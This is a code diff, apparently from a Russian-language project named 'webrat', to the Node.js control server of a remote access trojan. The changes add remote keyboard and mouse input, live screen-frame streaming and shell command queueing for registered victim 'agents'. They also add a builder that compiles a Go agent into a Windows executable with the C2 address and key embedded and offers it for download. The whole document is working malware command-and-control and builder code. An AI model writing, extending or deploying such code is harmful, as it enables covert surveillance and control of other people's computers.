@@ -3,7 +3,7 @@ const http = require('node:http');
 const fs = require('node:fs');
 const path = require('node:path');
 const crypto = require('node:crypto');
-const { zip } = require('./zip');
+const { execFile } = require('node:child_process');
 const db = require('./db');
 const auth = require('./auth');
 const pages = require('./pages');
@@ -13,6 +13,8 @@ const KEY = process.env.ACTIVATION_KEY || '123';
 const ROOT = __dirname;
 const ONLINE_MS = 15000;
 const MAX_BODY = 12 * 1024 * 1024;
+const GO_ROOT = path.join(ROOT, '.tools', 'go');
+const GO_BIN = path.join(GO_ROOT, 'bin', 'go');
 
 const CLIENTS = new Map();
 const BUILDS = new Map();
@@ -88,10 +90,13 @@ function serveStatic(res, p) {
 
 const STATIC_EXT = new Set(Object.keys(TYPES));
 const clientIp = (req) => String(req.headers['x-forwarded-for'] || '').split(',')[0].trim() || '—';
+const safeName = (s) => String(s || '').replace(/[^\w.-]+/g, '_').slice(0, 40);
 
 function view(c) {
-  const on = Date.now() - c.last < ONLINE_MS;
-  return { id: c.id, host: c.host, os: c.os, user: c.user, ip: c.ip, tag: c.tag, build: c.build, status: on ? 'on' : 'off', last: c.last };
+  return {
+    id: c.id, host: c.host, os: c.os, user: c.user, ip: c.ip, tag: c.tag,
+    build: c.build, status: Date.now() - c.last < ONLINE_MS ? 'on' : 'off', last: c.last
+  };
 }
 
 function queue(id, type, arg, data) {
@@ -115,7 +120,30 @@ function waitOut(c, cid, ms = 25000) {
   });
 }
 
-const safeName = (s) => String(s || '').replace(/[^\w.-]+/g, '_').slice(0, 40);
+function goEnv() {
+  return {
+    ...process.env,
+    GOROOT: GO_ROOT,
+    PATH: `${path.join(GO_ROOT, 'bin')}:${process.env.PATH || ''}`,
+    GOCACHE: '/tmp/gocache',
+    GOPATH: '/tmp/gopath',
+    HOME: '/tmp',
+    GOTOOLCHAIN: 'local',
+    GOOS: 'windows',
+    GOARCH: 'amd64',
+    CGO_ENABLED: '0',
+    GOFLAGS: '-p=1'
+  };
+}
+
+const exec = (file, args, opts) => new Promise((resolve, reject) => {
+  execFile(file, args, opts, (err, stdout, stderr) => {
+    if (err) return reject(new Error(String(stderr || err.message).slice(0, 4000)));
+    resolve(stdout);
+  });
+});
+
+if (!fs.existsSync(GO_BIN)) console.warn('go toolchain не найден — проверь setup-go.sh');
 
 const server = http.createServer(async (req, res) => {
   const url = new URL(req.url, `http://${req.headers.host || 'localhost'}`);
@@ -133,7 +161,7 @@ const server = http.createServer(async (req, res) => {
     if (p === '/api/agent/register') {
       const b = await readBody(req);
       const id = String(b.id || '').slice(0, 64) || crypto.randomBytes(8).toString('hex');
-      const c = CLIENTS.get(id) || { id, first: Date.now(), queue: [], out: new Map() };
+      const c = CLIENTS.get(id) || { id, first: Date.now(), queue: [], out: new Map(), stream: false, scale: 2 };
       Object.assign(c, {
         host: String(b.host || '?').slice(0, 64),
         os: String(b.os || '?').slice(0, 64),
@@ -152,7 +180,7 @@ const server = http.createServer(async (req, res) => {
       const c = CLIENTS.get(String(b.id || ''));
       if (!c) return json(res, 404, { error: 'unknown' });
       c.last = Date.now();
-      return json(res, 200, { commands: c.queue.splice(0, 5) });
+      return json(res, 200, { commands: c.queue.splice(0, 8), stream: !!c.stream, scale: c.scale || 2 });
     }
 
     if (p === '/api/agent/result') {
@@ -162,6 +190,14 @@ const server = http.createServer(async (req, res) => {
       c.last = Date.now();
       c.out.set(String(b.cid), { ok: !!b.ok, data: String(b.data || '') });
       while (c.out.size > 60) c.out.delete(c.out.keys().next().value);
+      return json(res, 200, { ok: true });
+    }
+
+    if (p === '/api/agent/frame') {
+      const c = CLIENTS.get(String(req.headers['x-id'] || ''));
+      if (!c) return json(res, 404, {});
+      c.frame = await readRaw(req);
+      c.frameAt = Date.now();
       return json(res, 200, { ok: true });
     }
 
@@ -221,8 +257,29 @@ const server = http.createServer(async (req, res) => {
       if (!c) return json(res, 404, { error: 'клиент не найден' });
       const b = await readBody(req, MAX_BODY);
       const cid = queue(c.id, String(b.type || 'shell'), String(b.arg || ''), b.data);
-      const out = await waitOut(c, cid);
-      return json(res, 200, out);
+      return json(res, 200, await waitOut(c, cid));
+    }
+
+    if (action === 'input' && req.method === 'POST') {
+      if (!c) return json(res, 404, { error: 'клиент не найден' });
+      const b = await readBody(req);
+      queue(c.id, 'input', JSON.stringify(b));
+      return json(res, 200, { ok: true });
+    }
+
+    if (action === 'stream' && req.method === 'POST') {
+      if (!c) return json(res, 404, { error: 'клиент не найден' });
+      const b = await readBody(req);
+      c.stream = !!b.on;
+      c.scale = Number(b.scale) === 1 ? 1 : 2;
+      if (!c.stream) c.frame = null;
+      return json(res, 200, { ok: true, stream: c.stream });
+    }
+
+    if (action === 'frame' && req.method === 'GET') {
+      if (!c || !c.frame) { res.writeHead(204); return res.end(); }
+      res.writeHead(200, { 'Content-Type': 'image/jpeg', 'Cache-Control': 'no-store' });
+      return res.end(c.frame);
     }
 
     if (action === 'kill' && req.method === 'POST') {
@@ -260,37 +317,36 @@ const server = http.createServer(async (req, res) => {
       const target = url.searchParams.get('path') || '';
       const raw = await readRaw(req);
       const cid = queue(c.id, 'up', target, raw.toString('base64'));
-      const out = await waitOut(c, cid);
-      return json(res, 200, out);
+      return json(res, 200, await waitOut(c, cid));
     }
   }
 
   if (p === '/api/build' && req.method === 'POST') {
     if (!user) return json(res, 401, { error: 'auth' });
+    if (!fs.existsSync(GO_BIN)) return json(res, 500, { error: 'go toolchain не установлен на хосте' });
+
     const b = await readBody(req);
     const id = crypto.randomBytes(4).toString('hex');
     const name = safeName(b.name) || `build_${id}`;
+    const tag = safeName(b.tag) || 'default';
     const c2 = String(b.c2 || '').trim().replace(/\/+$/, '') || `https://${req.headers.host}`;
-    const features = Array.isArray(b.features) ? b.features.map((f) => safeName(f)).filter(Boolean) : [];
 
-    const src = fs.readFileSync(path.join(ROOT, 'agent.js'), 'utf8')
-      .replaceAll('__C2__', c2)
-      .replaceAll('__KEY__', KEY)
-      .replaceAll('__TAG__', safeName(b.tag) || 'default')
-      .replaceAll('__BUILD__', name)
-      .replaceAll('__FEATURES__', JSON.stringify(features));
-
-    const archive = zip([
-      { name: `${name}/agent.js`, data: src },
-      { name: `${name}/config.json`, data: JSON.stringify({ c2, tag: safeName(b.tag) || 'default', build: name, features }, null, 2) },
-      { name: `${name}/start.bat`, data: '@echo off\r\nnode "%~dp0agent.js"\r\npause\r\n' },
-      { name: `${name}/README.txt`, data: `webrat build ${name}\nc2: ${c2}\nтег: ${safeName(b.tag) || 'default'}\nфункции: ${features.join(', ') || '—'}\n\nзапуск: установи Node.js 20+, затем start.bat\n` }
-    ]);
-
-    for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
-    BUILDS.set(id, { zip: archive, file: `${name}.zip`, at: Date.now() });
-
-    return json(res, 200, { id, file: `${name}.zip`, size: archive.length, url: `/download/${id}` });
+    const dir = fs.mkdtempSync('/tmp/wr-');
+    const out = path.join(dir, `${name}.exe`);
+    try {
+      fs.copyFileSync(path.join(ROOT, 'agent.go'), path.join(dir, 'agent.go'));
+      fs.writeFileSync(path.join(dir, 'go.mod'), 'module agent\n\ngo 1.21\n');
+      const ld = `-s -w -X main.c2=${c2} -X main.key=${KEY} -X main.tag=${tag} -X main.build=${name}`;
+      await exec(GO_BIN, ['build', '-trimpath', '-ldflags', ld, '-o', out, '.'], { cwd: dir, env: goEnv(), timeout: 180000, maxBuffer: 8 * 1024 * 1024 });
+      const exe = fs.readFileSync(out);
+      for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
+      BUILDS.set(id, { exe, file: `${name}.exe`, at: Date.now() });
+      return json(res, 200, { id, file: `${name}.exe`, size: exe.length, url: `/download/${id}` });
+    } catch (e) {
+      return json(res, 500, { error: String(e.message || e).slice(0, 1500) });
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
   }
 
   if (p.startsWith('/download/') && req.method === 'GET') {
@@ -298,11 +354,11 @@ const server = http.createServer(async (req, res) => {
     const b = BUILDS.get(p.slice('/download/'.length));
     if (!b) return notFound(res);
     res.writeHead(200, {
-      'Content-Type': 'application/zip',
-      'Content-Length': b.zip.length,
+      'Content-Type': 'application/vnd.microsoft.portable-executable',
+      'Content-Length': b.exe.length,
       'Content-Disposition': `attachment; filename="${b.file}"`
     });
-    return res.end(b.zip);
+    return res.end(b.exe);
   }
 
   if (p === '/app' && req.method === 'GET') {
@@ -325,7 +381,8 @@ const server = http.createServer(async (req, res) => {
     const id = decodeURIComponent(p.slice('/app/client/'.length));
     const c = CLIENTS.get(id);
     if (!c) return notFound(res);
-    const tab = ['rd', 'fm', 'sh'].includes(url.searchParams.get('tab')) ? url.searchParams.get('tab') : 'rd';
+    const raw = url.searchParams.get('tab');
+    const tab = ['rd', 'fm', 'sh'].includes(raw) ? raw : 'rd';
     return html(res, 200, pages.clientPage(user, view(c), tab));
   }
 
